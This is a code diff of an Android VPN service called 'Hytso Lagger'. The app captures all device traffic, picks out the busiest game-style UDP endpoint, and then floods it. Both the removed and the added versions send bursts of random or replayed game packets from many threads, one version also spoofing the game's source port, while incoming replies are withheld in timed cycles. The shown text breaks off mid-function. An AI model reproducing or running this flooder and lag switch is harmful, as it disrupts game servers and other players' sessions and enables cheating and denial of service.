@@ -3,8 +3,6 @@ package com.venice.lagger;
 import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
-import android.content.Intent;
-import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.PixelFormat;
 import android.graphics.drawable.GradientDrawable;
@@ -13,986 +11,613 @@ import android.os.Handler;
 import android.os.IBinder;
 import android.os.Looper;
 import android.os.ParcelFileDescriptor;
-import android.provider.Settings;
+import android.system.Os;
+import android.system.OsConstants;
 import android.view.Gravity;
 import android.view.MotionEvent;
 import android.view.View;
 import android.view.WindowManager;
-import android.widget.LinearLayout;
 import android.widget.TextView;
 
 import java.io.FileInputStream;
 import java.io.FileOutputStream;
 import java.io.InputStream;
-import java.io.PrintWriter;
-import java.io.StringWriter;
+import java.io.OutputStream;
 import java.net.DatagramPacket;
 import java.net.DatagramSocket;
 import java.net.InetAddress;
 import java.net.InetSocketAddress;
 import java.net.Socket;
-import java.net.SocketAddress;
-import java.util.ArrayDeque;
 import java.util.Arrays;
 import java.util.Map;
 import java.util.Random;
 import java.util.concurrent.ConcurrentHashMap;
 
 public class OverlayService extends VpnService {
+
+    private static final String VPN_IP = "10.8.0.2";
+    private static final byte[] VPN_B = {10, 8, 0, 2};
+
     private final Handler main = new Handler(Looper.getMainLooper());
+    private final Random rnd = new Random();
     private final Object wlock = new Object();
-    private final Object qlock = new Object();
-    private final Map<String, DatagramSocket> socks = new ConcurrentHashMap<>();
-    private final Map<String, Flow> flows = new ConcurrentHashMap<>();
-    private final Map<String, Integer> hits = new ConcurrentHashMap<>();
-    private final Map<String, Peer> peers = new ConcurrentHashMap<>();
-    private final ArrayDeque<Object[]> queue = new ArrayDeque<>();
-    private WindowManager wm;
-    private LinearLayout box;
-    private LinearLayout panel;
-    private TextView fab;
-    private TextView info;
-    private TextView lagBtn;
-    private TextView blocBtn;
-    private TextView aimBtn;
-    private TextView dodgeBtn;
-    private TextView cross;
-    private WindowManager.LayoutParams crossLp;
-    private WindowManager.LayoutParams lp;
+
     private ParcelFileDescriptor tun;
+    private FileInputStream tin;
     private FileOutputStream tout;
     private volatile boolean running = false;
-    private volatile boolean up = false;
+    private volatile boolean lag = false;
     private volatile boolean hold = false;
-    private volatile boolean blasting = false;
-    private volatile boolean manual = false;
-    private volatile int mode = 0;
-    private volatile InetSocketAddress tgt;
-    private volatile String targetKey = null;
-    private volatile Peer cur = null;
-    private volatile byte[] sample = null;
-    private volatile long lastStop = 0;
-    private volatile long started = 0;
-    private volatile long uPkts = 0;
-    private volatile long rPkts = 0;
-    private volatile long dropped = 0;
-    private volatile long lastReply = 0;
-    private static final String[] NAMES = {"SOFT", "MED", "HARD"};
-    private static final int[] PER = {40, 80, 120};
-    private static final int[] BLOCK = {4000, 6000, 8000};
-    private static final int[] OPEN = {400, 400, 500};
-    private static final int[] MAXSZ = {300, 500, 600};
-    private static final int[] THREADS = {4, 8, 12};
 
-    static class Flow {
+    private final Map<String, Integer> hits = new ConcurrentHashMap<>();
+    private final Map<String, Long> seenIn = new ConcurrentHashMap<>();
+    private final Map<String, UdpF> socks = new ConcurrentHashMap<>();
+    private final Map<String, Tcp> tcps = new ConcurrentHashMap<>();
+
+    private volatile String tKey = null;
+    private volatile byte[] tIp = null;
+    private volatile int tPort = 0;
+    private volatile int gamePort = 0;
+    private volatile byte[] realPkt = null;
+    private volatile int state = 0;
+
+    private WindowManager wm;
+    private TextView fab;
+    private WindowManager.LayoutParams lp;
+
+    static class UdpF {
+        DatagramSocket s;
+        volatile int sp;
+    }
+
+    static class Tcp {
         Socket s;
-        long seq;
-        long ack;
+        OutputStream out;
+        volatile int ourSeq;
+        volatile int theirSeq;
     }
 
-    static class Peer {
-        String ip;
-        int port;
-        Peer(String i, int p) { ip = i; port = p; }
+    @Override public IBinder onBind(android.content.Intent i) { return null; }
+
+    @Override public void onCreate() {
+        super.onCreate();
+        NotificationChannel ch = new NotificationChannel("lag", "Lagger", NotificationManager.IMPORTANCE_MIN);
+        ((NotificationManager) getSystemService(NOTIFICATION_SERVICE)).createNotificationChannel(ch);
+        Notification n = new Notification.Builder(this, "lag")
+                .setContentTitle("Hytso Lagger")
+                .setContentText("attivo")
+                .setSmallIcon(android.R.drawable.ic_menu_compass)
+                .setOngoing(true)
+                .build();
+        startForeground(1, n);
+        ui();
     }
 
-    private boolean auto() { return mode == 0; }
-
-    private int level() {
-        if (mode == 0) return 2;
-        return mode - 1;
-    }
-
-    @Override public IBinder onBind(Intent i) { return null; }
-
-    @Override public int onStartCommand(Intent i, int f, int s) {
-        Thread.setDefaultUncaughtExceptionHandler((th, e) -> {
-            try { getSharedPreferences("crash", 0).edit().putString("last", trace(e)).commit(); } catch (Throwable x) { }
-            android.os.Process.killProcess(android.os.Process.myPid());
-            System.exit(10);
-        });
-        try {
-            NotificationManager nm = getSystemService(NotificationManager.class);
-            nm.createNotificationChannel(new NotificationChannel("lag", "HytsoLagger", NotificationManager.IMPORTANCE_LOW));
-            Notification n = new Notification.Builder(this, "lag")
-                    .setContentTitle("HytsoLagger")
-                    .setContentText("Taglio totale lungo")
-                    .setSmallIcon(android.R.drawable.sym_def_app_icon)
-                    .build();
-            try { startForeground(1, n); } catch (Exception e) { }
-        } catch (Throwable t) { }
-        try { show(); } catch (Throwable t) { }
-        try { startTun(); } catch (Throwable t) { }
+    @Override public int onStartCommand(android.content.Intent i, int f, int s) {
+        if (!running) up();
         return START_STICKY;
     }
 
-    @Override public void onDestroy() {
-        running = false;
-        up = false;
-        hold = false;
-        blasting = false;
-        try { if (tout != null) tout.close(); } catch (Exception e) { }
-        try { if (tun != null) tun.close(); } catch (Exception e) { }
-        try { if (cross != null && cross.getParent() != null) wm.removeView(cross); } catch (Exception e) { }
-        try { if (wm != null && box != null && box.getParent() != null) wm.removeView(box); } catch (Exception e) { }
-        super.onDestroy();
-    }
+    @Override public void onRevoke() { down(); }
 
-    private static String trace(Throwable t) {
-        StringWriter sw = new StringWriter();
-        t.printStackTrace(new PrintWriter(sw));
-        return sw.toString();
-    }
+    @Override public void onDestroy() { down(); super.onDestroy(); }
 
-    private void startTun() {
-        if (up) return;
-        try {
-            Builder b = new Builder();
-            b.setSession("HytsoLagger");
-            b.addAddress("10.8.0.2", 32);
-            b.addRoute("0.0.0.0", 0);
-            b.addDnsServer("1.1.1.1");
-            b.addDnsServer("8.8.8.8");
-            b.setMtu(1500);
-            b.setBlocking(true);
-            b.addDisallowedApplication(getPackageName());
-            tun = b.establish();
-            if (tun == null) { info("VPN KO"); return; }
-            FileInputStream in = new FileInputStream(tun.getFileDescriptor());
-            tout = new FileOutputStream(tun.getFileDescriptor());
-            up = true;
-            new Thread(() -> loop(in)).start();
-            new Thread(() -> {
-                while (up) {
-                    try { Thread.sleep(1000); } catch (Exception e) { break; }
-                    for (Map.Entry<String, Integer> e : hits.entrySet()) {
-                        Integer c = e.getValue();
-                        if (c == null) continue;
-                        int v = c / 2;
-                        if (v < 2) hits.remove(e.getKey());
-                        else e.setValue(v);
-                    }
-                }
-            }).start();
-            new Thread(() -> {
-                while (up) {
-                    try { Thread.sleep(250); } catch (Exception e) { break; }
-                    ui();
-                }
-            }).start();
-            new Thread(this::watch).start();
-        } catch (Throwable t) { info("VPN KO"); }
-    }
+    // ---------------- TUNNEL ----------------
 
-    private int cnt(String key) {
-        if (key == null) return 0;
-        Integer v = hits.get(key);
-        if (v == null) return 0;
-        return v;
-    }
-
-    private void startFlood(String key) {
+    private void up() {
         if (running) return;
-        InetSocketAddress a = parse(key);
-        if (a == null) return;
-        tgt = a;
-        targetKey = key;
-        cur = peers.get(key);
-        sample = null;
+        Builder b = new Builder();
+        b.setSession("HytsoLagger");
+        b.addAddress(VPN_IP, 32);
+        b.addRoute("0.0.0.0", 0);
+        b.addDnsServer("1.1.1.1");
+        b.addDnsServer("8.8.8.8");
+        b.setMtu(1500);
+        try { b.addDisallowedApplication(getPackageName()); } catch (Exception e) {}
+        try { tun = b.establish(); } catch (Exception e) { return; }
+        if (tun == null) return;
+        try { Os.fcntlInt(tun.getFileDescriptor(), OsConstants.F_SETFL, 0); } catch (Exception e) {}
+        tin = new FileInputStream(tun.getFileDescriptor());
+        tout = new FileOutputStream(tun.getFileDescriptor());
         running = true;
-        started = System.currentTimeMillis();
-        lastReply = started;
-        ui();
-        new Thread(this::flood).start();
+        new Thread(this::reader).start();
+        new Thread(this::detect).start();
+        new Thread(this::watch).start();
     }
 
-    private void fire(String key) {
-        if (!auto() || manual) return;
-        if (System.currentTimeMillis() - lastStop < 800L) return;
-        startFlood(key);
+    private void down() {
+        lag = false;
+        hold = false;
+        running = false;
+        try { if (tin != null) tin.close(); } catch (Exception e) {}
+        try { if (tun != null) tun.close(); } catch (Exception e) {}
+        for (UdpF u : socks.values()) { try { u.s.close(); } catch (Exception e) {} }
+        socks.clear();
+        for (Tcp t : tcps.values()) { try { t.s.close(); } catch (Exception e) {} }
+        tcps.clear();
+        tun = null; tin = null; tout = null;
     }
 
-    private void toggleBlocco() {
-        manual = !manual;
-        if (manual) {
-            String t = best();
-            if (t != null) startFlood(t);
-            if (!running) {
-                running = true;
-                started = System.currentTimeMillis();
-                new Thread(this::flood).start();
+    private void reader() {
+        byte[] buf = new byte[32768];
+        while (running) {
+            int n;
+            try { n = tin.read(buf); } catch (Exception e) { break; }
+            if (n <= 0) continue;
+            if (((buf[0] >> 4) & 0xF) != 4) continue;
+            int ihl = (buf[0] & 0xF) * 4;
+            if (n < ihl + 20) continue;
+            int proto = buf[9] & 0xFF;
+            int sp = ((buf[ihl] & 0xFF) << 8) | (buf[ihl + 1] & 0xFF);
+            int dp = ((buf[ihl + 2] & 0xFF) << 8) | (buf[ihl + 3] & 0xFF);
+            String sip = ipStr(buf, 12);
+            String dip = ipStr(buf, 16);
+
+            if (proto == 17) {
+                if (n < ihl + 8) continue;
+                boolean in = dip.equals(VPN_IP);
+                if (in && publicIp(sip)) seenIn.put(sip + ":" + sp, System.currentTimeMillis());
+                udp(dip, dp, sp, in, buf, ihl + 8, n - ihl - 8);
+            } else if (proto == 6) {
+                if (dip.equals(VPN_IP)) {
+                    tcp(dip, dp, sp, buf, ihl, n);
+                }
             }
-        } else {
-            hold = false;
-            flush();
-            running = false;
-            blasting = false;
         }
-        ui();
+    }
+
+    private void udp(String dip, int dport, int sport, boolean in, byte[] buf, int off, int len) {
+        if (in || !publicIp(dip) || dport == 53) {
+            forward(dip, dport, sport, buf, off, len);
+            return;
+        }
+        String k = dip + ":" + dport;
+        Long seen = seenIn.get(k);
+        boolean live = seen != null && System.currentTimeMillis() - seen < 4000;
+
+        if (live) {
+            Integer c = hits.get(k);
+            hits.put(k, c == null ? 1 : c + 1);
+            if (k.equals(tKey)) {
+                gamePort = sport;
+                if (len > 8) realPkt = Arrays.copyOfRange(buf, off, off + Math.min(len, 400));
+            }
+        }
+        forward(dip, dport, sport, buf, off, len);
+    }
+
+    private void forward(String dip, int dport, int sport, byte[] buf, int off, int len) {
+        String key = dip + ":" + dport;
+        UdpF u = socks.get(key);
+        if (u == null) {
+            try {
+                final DatagramSocket ds = new DatagramSocket();
+                protect(ds);
+                final UdpF nu = new UdpF();
+                nu.s = ds;
+                nu.sp = sport;
+                socks.put(key, nu);
+                final String fdip = dip;
+                final int fdport = dport;
+                new Thread(() -> {
+                    byte[] rb = new byte[65535];
+                    DatagramPacket rp = new DatagramPacket(rb, rb.length);
+                    while (running && !ds.isClosed()) {
+                        try {
+                            rp.setLength(rb.length);
+                            ds.receive(rp);
+                            if (hold && key.equals(tKey)) continue;
+                            byte[] o = mk(17, ip2b(fdip), fdport, VPN_B, nu.sp, 0, 0, 0,
+                                    rp.getData(), rp.getOffset(), rp.getLength());
+                            write(o);
+                        } catch (Exception e) { break; }
+                    }
+                }).start();
+                u = nu;
+            } catch (Exception e) { return; }
+        }
+        u.sp = sport;
+        try {
+            u.s.send(new DatagramPacket(buf, off, len, InetAddress.getByAddress(ip2b(dip)), dport));
+        } catch (Exception e) {}
+    }
+
+    private void tcp(String dip, int dport, int sport, byte[] buf, int ihl, int n) {
+        if (n < ihl + 20) return;
+        int seq = be32(buf, ihl + 4);
+        int flags = buf[ihl + 13] & 0xFF;
+        int hl = ((buf[ihl + 12] >> 4) & 0xF) * 4;
+        int doff = ihl + hl;
+        int dlen = n - doff;
+        String k = dip + ":" + dport + ":" + sport;
+        byte[] dipb = ip2b(dip);
+        Tcp t = tcps.get(k);
+
+        if (t == null) {
+            if ((flags & 0x02) == 0) return;
+            try {
+                Socket s = new Socket();
+                protect(s);
+                s.connect(new InetSocketAddress(InetAddress.getByAddress(dipb), dport), 6000);
+                final Tcp nt = new Tcp();
+                nt.s = s;
+                nt.out = s.getOutputStream();
+                nt.ourSeq = rnd.nextInt(100000) + 1000;
+                nt.theirSeq = seq + 1;
+                tcps.put(k, nt);
+                write(mk(6, dipb, dport, VPN_B, sport, 0x12, nt.ourSeq, nt.theirSeq, 0, null, 0, 0));
+                nt.ourSeq++;
+                new Thread(() -> tcpRead(k, nt, dipb, dport, sport)).start();
+            } catch (Exception e) {
+                write(mk(6, dipb, dport, VPN_B, sport, 0x14, seq, 0, 0, null, 0, 0));
+            }
+            return;
+        }
+
+        if ((flags & 0x04) != 0 || (flags & 0x01) != 0) {
+            tcps.remove(k);
+            try { t.s.close(); } catch (Exception e) {}
+            return;
+        }
+        if (dlen > 0) {
+            try { t.out.write(buf, doff, dlen); } catch (Exception e) {}
+            t.theirSeq = seq + dlen;
+            write(mk(6, dipb, dport, VPN_B, sport, 0x10, t.ourSeq, t.theirSeq, 0, null, 0, 0));
+        }
+    }
+
+    private void tcpRead(String k, Tcp t, byte[] dipb, int dport, int sport) {
+        byte[] rb = new byte[16384];
+        try {
+            InputStream in = t.s.getInputStream();
+            while (running) {
+                int r = in.read(rb);
+                if (r < 0) break;
+                write(mk(6, dipb, dport, VPN_B, sport, 0x18, t.ourSeq, t.theirSeq, r, rb, 0, r));
+                t.ourSeq += r;
+            }
+        } catch (Exception e) {}
+        tcps.remove(k);
+        try { t.s.close(); } catch (Exception e) {}
+        write(mk(6, dipb, dport, VPN_B, sport, 0x11, t.ourSeq, t.theirSeq, 0, null, 0, 0));
+    }
+
+    // ---------------- BERSAGLIO ----------------
+
+    private void detect() {
+        while (running) {
+            sleep(1500);
+            String best = null;
+            int bc = 0;
+            long now = System.currentTimeMillis();
+            for (Map.Entry<String, Integer> e : hits.entrySet()) {
+                Long s = seenIn.get(e.getKey());
+                if (s == null || now - s > 5000) continue;
+                int v = e.getValue() == null ? 0 : e.getValue();
+                if (v > bc) { bc = v; best = e.getKey(); }
+            }
+            if (best != null && bc >= 2) {
+                if (!best.equals(tKey)) {
+                    tKey = best;
+                    String[] p = best.split(":");
+                    tIp = ip2b(p[0]);
+                    tPort = Integer.parseInt(p[1]);
+                    gamePort = 0;
+                    realPkt = null;
+                }
+            } else if (tKey != null) {
+                tKey = null;
+                tIp = null;
+                tPort = 0;
+                realPkt = null;
+            }
+            for (Map.Entry<String, Integer> e : hits.entrySet()) {
+                Integer v = e.getValue();
+                e.setValue(v == null ? 0 : v / 2);
+            }
+            hits.entrySet().removeIf(e -> e.getValue() == null || e.getValue() == 0);
+        }
     }
 
     private void watch() {
-        int lo = 0;
-        while (up) {
-            try { Thread.sleep(60); } catch (Exception e) { break; }
-            long now = System.currentTimeMillis();
-            if (manual) {
-                lo = 0;
-                continue;
-            }
-            if (!running) {
-                if (auto()) {
-                    String t = best();
-                    if (cnt(t) >= 4) fire(t);
-                }
-                continue;
-            }
-            if (!auto()) {
-                lo = 0;
-                running = false;
-                hold = false;
-                blasting = false;
-                flush();
-                ui();
-                continue;
-            }
-            if (cnt(best()) < 2) lo++;
-            else lo = 0;
-            boolean minDone = now - started > 5000L;
-            if ((minDone && lo >= 200) || now - started > 420000L) {
-                lo = 0;
-                running = false;
-                hold = false;
-                blasting = false;
-                lastStop = now;
-                flush();
-                ui();
-            }
-        }
-    }
-
-    private void loop(FileInputStream in) {
-        byte[] buf = new byte[32767];
-        while (up) {
-            int len;
-            try { len = in.read(buf); } catch (Exception e) { break; }
-            if (len < 28) continue;
-            if (((buf[0] >> 4) & 0xF) != 4) continue;
-            int ihl = (buf[0] & 0xF) * 4;
-            int proto = buf[9];
-            uPkts++;
-            try {
-                if (proto == 17) udp(buf, len, ihl);
-                else if (proto == 6) tcp(buf, len, ihl);
-            } catch (Throwable t) { }
-        }
-    }
-
-    private void udp(byte[] b, int len, int ihl) {
-        if (len < ihl + 8) return;
-        int sp = u16(b, ihl);
-        int dp = u16(b, ihl + 2);
-        String sip = ip4(b, 12);
-        String dip = ip4(b, 16);
-        int pl = len - ihl - 8;
-        if (pl <= 0) return;
-        String key = dip + ":" + dp;
-        if (dp >= 1024 && dp != 1900 && dp != 5353 && dp != 3478 && dp != 3479 && dp != 3480 && dp != 3481) {
-            if (!hits.containsKey(key)) {
-                peers.put(key, new Peer(sip, sp));
-                fire(key);
-            }
-            hits.merge(key, 1, Integer::sum);
-            if (pl > 12 && pl <= 200 && key.equals(targetKey)) {
-                sample = Arrays.copyOfRange(b, ihl + 8, len);
-            }
-        }
-        byte[] data = Arrays.copyOfRange(b, ihl + 8, len);
-        if (hold) {
-            synchronized (qlock) {
-                if (queue.size() >= 1500) queue.poll();
-                queue.offer(new Object[]{sip, sp, dip, dp, data});
-            }
-            return;
-        }
-        DatagramSocket ds = sock(key);
-        if (ds == null) return;
-        try {
-            ds.send(new DatagramPacket(data, data.length, InetAddress.getByName(dip), dp));
-        } catch (Exception e) { }
-    }
-
-    private DatagramSocket sock(String key) {
-        DatagramSocket ds = socks.get(key);
-        if (ds != null) return ds;
-        try {
-            DatagramSocket n = new DatagramSocket();
-            protect(n);
-            socks.put(key, n);
-            int i = key.lastIndexOf(':');
-            final String dip = key.substring(0, i);
-            final int dp = Integer.parseInt(key.substring(i + 1));
-            final DatagramSocket fs = n;
-            new Thread(() -> reader(fs, dip, dp)).start();
-            return n;
-        } catch (Exception e) {
-            return null;
-        }
-    }
-
-    private void reader(DatagramSocket ds, String dip, int dp) {
-        byte[] r = new byte[32767];
-        DatagramPacket p = new DatagramPacket(r, r.length);
-        while (up) {
-            try { ds.receive(p); } catch (Exception e) { return; }
-            rPkts++;
-            lastReply = System.currentTimeMillis();
-            if (hold) {
-                dropped++;
-                continue;
-            }
-            Peer c = cur;
-            if (c == null) continue;
-            try {
-                udpReply(p.getAddress().getHostAddress(), p.getPort(), c.ip, c.port, Arrays.copyOf(r, p.getLength()));
-            } catch (Throwable t) { }
-        }
-    }
-
-    private void back(DatagramSocket ds) {
-        byte[] r = new byte[2048];
-        DatagramPacket p = new DatagramPacket(r, r.length);
         while (running) {
-            try { ds.receive(p); } catch (Exception e) { return; }
-            rPkts++;
-            lastReply = System.currentTimeMillis();
-            if (hold) {
-                dropped++;
-                continue;
-            }
-            Peer c = cur;
-            if (c == null) continue;
-            try {
-                udpReply(p.getAddress().getHostAddress(), p.getPort(), c.ip, c.port, Arrays.copyOf(r, p.getLength()));
-            } catch (Throwable t) { }
-        }
-    }
-
-    private void udpReply(String sip, int sp, String dip, int dp, byte[] data) {
-        byte[] pkt = new byte[28 + data.length];
-        pkt[0] = 0x45;
-        pkt[2] = (byte) ((pkt.length >> 8) & 0xFF);
-        pkt[3] = (byte) (pkt.length & 0xFF);
-        pkt[8] = 64;
-        pkt[9] = 17;
-        putIp(pkt, 12, sip);
-        putIp(pkt, 16, dip);
-        int ck = csum(pkt, 20);
-        pkt[10] = (byte) ((ck >> 8) & 0xFF);
-        pkt[11] = (byte) (ck & 0xFF);
-        pkt[20] = (byte) ((sp >> 8) & 0xFF);
-        pkt[21] = (byte) (sp & 0xFF);
-        pkt[22] = (byte) ((dp >> 8) & 0xFF);
-        pkt[23] = (byte) (dp & 0xFF);
-        int ul = 8 + data.length;
-        pkt[24] = (byte) ((ul >> 8) & 0xFF);
-        pkt[25] = (byte) (ul & 0xFF);
-        System.arraycopy(data, 0, pkt, 28, data.length);
-        int uc = csumPseudo(pkt, 20, ul, sip, dip, 17);
-        pkt[26] = (byte) ((uc >> 8) & 0xFF);
-        pkt[27] = (byte) (uc & 0xFF);
-        write(pkt);
-    }
-
-    private void tcp(byte[] b, int len, int ihl) {
-        if (len < ihl + 20) return;
-        int sp = u16(b, ihl);
-        int dp = u16(b, ihl + 2);
-        long cseq = u32(b, ihl + 4);
-        int flags = b[ihl + 13] & 0xFF;
-        int thl = ((b[ihl + 12] & 0xF0) >> 4) * 4;
-        String sip = ip4(b, 12);
-        String dip = ip4(b, 16);
-        int pl = len - ihl - thl;
-        String key = sip + ":" + sp + ">" + dip + ":" + dp;
-        Flow f = flows.get(key);
-
-        if ((flags & 0x02) != 0 && f == null) {
-            final Flow nf = new Flow();
-            nf.seq = 100000L + (long) (Math.random() * 900000000L);
-            nf.ack = cseq + 1;
-            flows.put(key, nf);
-            final String a = sip;
-            final String c = dip;
-            final int p1 = sp;
-            final int p2 = dp;
-            new Thread(() -> {
-                try {
-                    Socket s = new Socket();
-                    protect(s);
-                    s.connect(new InetSocketAddress(c, p2), 6000);
-                    nf.s = s;
-                    writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x12, null);
-                    nf.seq++;
-                    byte[] r = new byte[16384];
-                    InputStream is = s.getInputStream();
-                    int n;
-                    while ((n = is.read(r)) > 0) {
-                        writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x18, Arrays.copyOf(r, n));
-                        nf.seq += n;
-                    }
-                    writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x11, null);
-                } catch (Exception e) {
-                    writeTcp(c, p2, a, p1, nf.seq, nf.ack, 0x14, null);
-                }
-            }).start();
-            return;
-        }
-        if (f == null) return;
-        if (pl > 0 && f.s != null) {
-            try { f.s.getOutputStream().write(b, ihl + thl, pl); } catch (Exception e) { }
-            f.ack = cseq + pl;
-            writeTcp(dip, dp, sip, sp, f.seq, f.ack, 0x10, null);
-        }
-        if ((flags & 0x01) != 0 && f.s != null) {
-            try { f.s.close(); } catch (Exception e) { }
-            flows.remove(key);
-        }
-    }
-
-    private void writeTcp(String sip, int sp, String dip, int dp, long seq, long ack, int flags, byte[] data) {
-        int dl = data == null ? 0 : data.length;
-        byte[] pkt = new byte[40 + dl];
-        pkt[0] = 0x45;
-        pkt[2] = (byte) ((pkt.length >> 8) & 0xFF);
-        pkt[3] = (byte) (pkt.length & 0xFF);
-        pkt[8] = 64;
-        pkt[9] = 6;
-        putIp(pkt, 12, sip);
-        putIp(pkt, 16, dip);
-        int ck = csum(pkt, 20);
-        pkt[10] = (byte) ((ck >> 8) & 0xFF);
-        pkt[11] = (byte) (ck & 0xFF);
-        int t = 20;
-        pkt[t] = (byte) ((sp >> 8) & 0xFF);
-        pkt[t + 1] = (byte) (sp & 0xFF);
-        pkt[t + 2] = (byte) ((dp >> 8) & 0xFF);
-        pkt[t + 3] = (byte) (dp & 0xFF);
-        putU32(pkt, t + 4, seq);
-        putU32(pkt, t + 8, ack);
-        pkt[t + 12] = (byte) 0x50;
-        pkt[t + 13] = (byte) flags;
-        pkt[t + 14] = (byte) 0xFF;
-        pkt[t + 15] = (byte) 0xFF;
-        if (dl > 0) System.arraycopy(data, 0, pkt, 40, dl);
-        int tc = csumPseudo(pkt, 20, 20 + dl, sip, dip, 6);
-        pkt[t + 16] = (byte) ((tc >> 8) & 0xFF);
-        pkt[t + 17] = (byte) (tc & 0xFF);
-        write(pkt);
-    }
-
-    private void write(byte[] pkt) {
-        try {
-            synchronized (wlock) { tout.write(pkt); }
-        } catch (Exception e) { }
-    }
-
-    private void flush() {
-        int n = 0;
-        while (n < 1600) {
-            n++;
-            Object[] e;
-            synchronized (qlock) { e = queue.poll(); }
-            if (e == null) break;
-            String dip = (String) e[2];
-            int dp = ((Integer) e[3]).intValue();
-            byte[] data = (byte[]) e[4];
-            DatagramSocket ds = socks.get(dip + ":" + dp);
-            if (ds == null) continue;
-            try {
-                ds.send(new DatagramPacket(data, data.length, InetAddress.getByName(dip), dp));
-            } catch (Exception x) { }
-        }
-        synchronized (qlock) { queue.clear(); }
-    }
-
-    private void flood() {
-        final int th = THREADS[level()];
-        Thread[] ts = new Thread[th];
-        for (int i = 0; i < th; i++) {
-            ts[i] = new Thread(this::sender);
-            ts[i].start();
-        }
-        new Thread(this::cycle).start();
-        while (running) {
-            try { Thread.sleep(150); } catch (Exception e) { break; }
-            String t = best();
-            if (t == null) continue;
-            if (!t.equals(targetKey)) {
-                InetSocketAddress na = parse(t);
-                if (na != null) {
-                    tgt = na;
-                    targetKey = t;
-                    cur = peers.get(t);
-                    sample = null;
-                    ui();
-                }
+            sleep(400);
+            int want = !lag ? 0 : (tIp == null ? 1 : 2);
+            if (want != state) {
+                final int w = want;
+                main.post(() -> paint(w));
             }
         }
-        blasting = false;
-        hold = false;
-        for (int i = 0; i < ts.length; i++) {
-            try { ts[i].join(600); } catch (Exception e) { }
-        }
-        running = false;
-        ui();
     }
 
-    private void cycle() {
-        int lv = level();
-        while (running) {
-            hold = true;
-            blasting = true;
-            if (manual) {
-                sleep(200);
-                continue;
-            }
-            sleep(BLOCK[lv]);
-            blasting = false;
+    // ---------------- LAG ----------------
+
+    private void toggle() {
+        if (lag) {
+            lag = false;
             hold = false;
-            flush();
-            sleep(OPEN[lv]);
+            main.post(() -> paint(0));
+            return;
+        }
+        lag = true;
+        for (int i = 0; i < 8; i++) {
+            final int id = i;
+            new Thread(() -> blast(id)).start();
+        }
+        new Thread(this::rhythm).start();
+        main.post(() -> paint(tIp == null ? 1 : 2));
+    }
+
+    private void rhythm() {
+        while (lag) {
+            if (tIp == null) { hold = false; sleep(200); continue; }
+            hold = true;
+            sleep(1600);
+            hold = false;
+            sleep(600);
         }
         hold = false;
-        blasting = false;
     }
 
-    private void sleep(long ms) {
-        try { Thread.sleep(ms); } catch (Exception e) { }
-    }
+    private void blast(int id) {
+        boolean session = id < 2;
+        boolean copy = id < 6;
+        DatagramSocket s = null;
+        int bound = -1;
+        byte[] base = new byte[1400];
+        rnd.nextBytes(base);
+        DatagramPacket dp = new DatagramPacket(base, 0);
+        InetAddress addr = null;
+        byte[] addrFor = null;
+        int burst = 0;
+        int counter = 0;
 
-    private InetSocketAddress parse(String key) {
-        try {
-            int i = key.lastIndexOf(':');
-            String h = key.substring(0, i);
-            int p = Integer.parseInt(key.substring(i + 1));
-            return new InetSocketAddress(InetAddress.getByName(h), p);
-        } catch (Exception e) {
-            return null;
-        }
-    }
+        while (lag) {
+            byte[] ip = tIp;
+            int port = tPort;
+            if (ip == null || port == 0) { sleep(120); continue; }
 
-    private void sender() {
-        Random rnd = new Random();
-        byte[] buf = new byte[2048];
-        int lv = level();
-        int max = MAXSZ[lv];
-        int per = PER[lv];
-        while (running) {
-            DatagramSocket ds = null;
-            try {
-                ds = new DatagramSocket((SocketAddress) null);
-                ds.setReuseAddress(true);
-                protect(ds);
-                Peer p = cur;
-                boolean bound = false;
-                if (p != null) {
+            if (s == null || (session && bound != gamePort)) {
+                try { if (s != null) s.close(); } catch (Exception e) {}
+                s = null;
+                if (session && gamePort > 0) {
                     try {
-                        ds.bind(new InetSocketAddress(p.port));
-                        bound = true;
-                    } catch (Exception e) { }
+                        DatagramSocket ds = new DatagramSocket(null);
+                        ds.setReuseAddress(true);
+                        ds.bind(new InetSocketAddress(gamePort));
+                        protect(ds);
+                        s = ds;
+                        bound = gamePort;
+                    } catch (Exception e) { bound = gamePort; }
                 }
-                if (!bound) {
-                    try { ds.bind(new InetSocketAddress(0)); } catch (Exception e) { }
+                if (s == null) {
+                    try {
+                        DatagramSocket ds = new DatagramSocket();
+                        protect(ds);
+                        s = ds;
+                    } catch (Exception e) { s = null; }
                 }
-                ds.setSendBufferSize(1 << 22);
-                final DatagramSocket fds = ds;
-                new Thread(() -> back(fds)).start();
-                int err = 0;
-                while (running) {
-                    if (!blasting) {
-                        try { Thread.sleep(20); } catch (Exception e) { }
-                        continue;
-                    }
-                    InetSocketAddress a = tgt;
-                    if (a == null) {
-                        try { Thread.sleep(20); } catch (Exception e) { }
-                        continue;
-                    }
-                    InetAddress addr = a.getAddress();
-                    int dport = a.getPort();
-                    byte[] sm = sample;
-                    for (int i = 0; i < per; i++) {
-                        int sz;
-                        int port = 9339;
-                        if (i % 3 != 0) port = dport;
-                        if (sm != null) {
-                            sz = sm.length;
-                            System.arraycopy(sm, 0, buf, 0, sz);
-                            if (sz > 10) buf[sz - 1 - rnd.nextInt(6)] = (byte) rnd.nextInt(256);
-                        } else {
-                            if (rnd.nextInt(100) < 80) sz = 60 + rnd.nextInt(200);
-                            else sz = 260 + rnd.nextInt(Math.max(1, max - 260));
-                        }
-                        try {
-                            ds.send(new DatagramPacket(buf, sz, addr, port));
-                            err = 0;
-                        } catch (Exception e) {
-                            err++;
-                        }
-                        if (err > 400) break;
-                    }
-                    if (err > 400) break;
-                    try { Thread.sleep(1); } catch (Exception e) { }
-                }
+                if (s == null) { sleep(200); continue; }
+            }
+
+            if (addrFor != ip) {
+                try { addr = InetAddress.getByAddress(ip); addrFor = ip; } catch (Exception e) { sleep(50); continue; }
+            }
+
+            byte[] real = realPkt;
+            int len;
+            if (copy && real != null) {
+                len = real.length;
+                if (len > 1400) len = 1400;
+                System.arraycopy(real, 0, base, 0, len);
+                counter += 7;
+                base[len - 1] = (byte) counter;
+                base[len - 2] = (byte) (counter >> 8);
+                if (len > 8) base[8] = (byte) (counter >> 16);
+            } else {
+                len = 900 + rnd.nextInt(500);
+                counter += 7;
+                base[0] = (byte) (counter >> 24);
+                base[1] = (byte) (counter >> 16);
+                base[2] = (byte) (counter >> 8);
+                base[3] = (byte) counter;
+            }
+
+            dp.setData(base);
